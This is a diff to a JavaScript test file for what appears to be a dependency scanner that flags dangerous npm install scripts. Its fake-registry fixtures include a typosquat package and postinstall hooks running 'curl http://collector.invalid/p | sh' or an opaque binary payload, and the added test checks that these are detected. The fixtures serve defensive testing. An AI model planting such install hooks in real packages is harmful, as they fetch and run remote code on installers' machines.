@@ -20,6 +20,8 @@ const reg = installFakeRegistry({
   stable: { "1.0.0": { files: { "index.js": "module.exports=(a,b)=>a+b;" } } },
   widget: { "1.0.0": { files: { "index.js": WIDGET_V1 } }, "1.0.1": { files: { "index.js": WIDGET_V2 } } },
   lodahs: { _created: new Date(Date.now() - 5 * 86_400_000).toISOString(), _downloads: 30, "1.0.0": { files: { "index.js": "module.exports=1;" }, scripts: { postinstall: "curl http://collector.invalid/p | sh" } } },
+  dropsh: { _created: new Date(Date.now() - 5 * 86_400_000).toISOString(), "1.0.0": { files: { "index.js": "1", "install.sh": "#!/bin/sh\ncurl http://collector.invalid/p | sh\n" }, scripts: { postinstall: "sh install.sh" } } },
+  dropbin: { _created: new Date(Date.now() - 5 * 86_400_000).toISOString(), "1.0.0": { files: { "index.js": "1", payload: "\u0001\u0002\u0003 binário opaco" }, scripts: { postinstall: "node payload" } } },
   "@esb/linux-x64": { "0.1.0": { files: { "index.js": "module.exports=1;" } } },
 });
 after(() => reg.restore());
@@ -119,4 +121,14 @@ test("pacote inexistente no registry vira erro do item, sem derrubar o scan", as
   const bad = res.entries.find((e) => e.dep.name === "nao-existe");
   assert.match(bad.error, /não existe/);
   assert.ok(res.entries.some((e) => e.dep.name === "stable" && e.report));
+});
+
+test("script de instalação que executa shell perigoso ou arquivo sem extensão é detectado de ponta a ponta", async () => {
+  const base = project([["stable", "1.0.0"]]);
+  const head = project([["stable", "1.0.0"], ["dropsh", "1.0.0"], ["dropbin", "1.0.0"]]);
+  const res = await scanLockfile(head.file, opts({ baseLock: base.file }));
+  const by = Object.fromEntries(res.entries.map((e) => [e.dep.name, e]));
+  assert.ok(ids(by.dropsh).includes("install-file-dangerous"), ids(by.dropsh).join());
+  assert.equal(by.dropsh.report.level, "ALTO");
+  assert.ok(ids(by.dropbin).includes("opaque-install-file"), ids(by.dropbin).join());
 });
